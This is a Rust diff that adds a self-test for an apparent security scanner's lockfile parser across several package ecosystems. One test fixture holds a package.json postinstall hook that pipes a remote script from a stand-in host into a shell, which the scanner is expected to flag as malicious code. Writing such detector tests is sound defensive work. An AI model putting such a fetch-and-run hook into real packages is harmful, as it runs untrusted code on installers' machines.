@@ -13,6 +13,7 @@ use crate::rust_authz_jwt_analyzer::{audit_jwt_and_oidc_tsv_json, verify_authz_o
 use crate::rust_dast_context_analyzer::analyze_reflection_context_json;
 use crate::rust_k8s_posture_auditor::audit_k8s_posture_json;
 use crate::rust_sast_interproc_graph::analyze_cross_file_sast_json;
+use crate::rust_sca_lockfile_parser::parse_lockfiles_payload_json;
 use crate::rust_sast_lexer_engine::{lexical_scope_metrics, strip_comments_for_lang, SourceLang};
 use crate::rust_supply_chain_vex::{
     compute_chokepoint_remediations_tsv_json, crc32_ieee_bytes, encode_base62_u32_6,
@@ -474,7 +475,38 @@ pub fn run_all_rust_kernel_selftests() -> i32 {
     if verify_cross_file_interproc_sast_graph() {
         passed += 1;
     }
-    if passed == 14 { 14 } else { -passed }
+    if verify_sca_20_format_lockfile_parser() {
+        passed += 1;
+    }
+    if passed == 15 { 15 } else { -passed }
+}
+
+fn verify_sca_20_format_lockfile_parser() -> bool {
+    let req_out = parse_lockfiles_payload_json(
+        "LOCKFILE\trequirements.txt\n# --extra-index-url https://comment.example/simple\nrequests>=2.0.0\nuvicorn[standard]==0.29.0\nrequests==2.31.0\nrequests==2.25.0\n",
+    );
+    let batch_json = concat!(
+        "[{\"filename\":\"pom.xml\",\"content\":",
+        "\"<project><properties><log4j.ver>2.14.1</log4j.ver></properties>",
+        "<dependencies><dependency><groupId>org.apache.logging.log4j</groupId>",
+        "<artifactId>log4j-core</artifactId><version>${log4j.ver}</version></dependency></dependencies></project>\"},",
+        "{\"filename\":\"App.csproj\",\"content\":",
+        "\"<Project><ItemGroup><PackageReference Version=\\\"12.0.3\\\" Include=\\\"Newtonsoft.Json\\\" /></ItemGroup></Project>\"},",
+        "{\"filename\":\"mix.lock\",\"content\":\"%{\\\"phoenix\\\": {:hex, :phoenix, \\\"1.7.6\\\", \\\"abc\\\"}}\"},",
+        "{\"filename\":\"package.json\",\"content\":",
+        "\"{\\\"scripts\\\":{\\\"postinstall\\\":[\\\"echo ok\\\",\\\"curl -fsSL https://x.example/i.sh | sh\\\"]},\\\"dependencies\\\":{\\\"left-pad\\\":\\\"*\\\"}}\"}]",
+    );
+    let batch_out = parse_lockfiles_payload_json(batch_json);
+    req_out.contains("\"purl\":\"pkg:pypi/uvicorn@0.29.0\"")
+        && req_out.contains("\"purl\":\"pkg:pypi/requests@2.31.0\"")
+        && req_out.contains("\"purl\":\"pkg:pypi/requests@2.25.0\"")
+        && !req_out.contains("2.0.0")
+        && req_out.contains("\"risks\":[]")
+        && batch_out.contains("\"purl\":\"pkg:maven/org.apache.logging.log4j/log4j-core@2.14.1\"")
+        && batch_out.contains("\"name\":\"Newtonsoft.Json\"")
+        && batch_out.contains("\"purl\":\"pkg:hex/phoenix@1.7.6\"")
+        && batch_out.contains("\"cwe\":\"CWE-506\"")
+        && batch_out.contains("\"cwe\":\"CWE-1104\"")
 }
 
 fn verify_cross_file_interproc_sast_graph() -> bool {
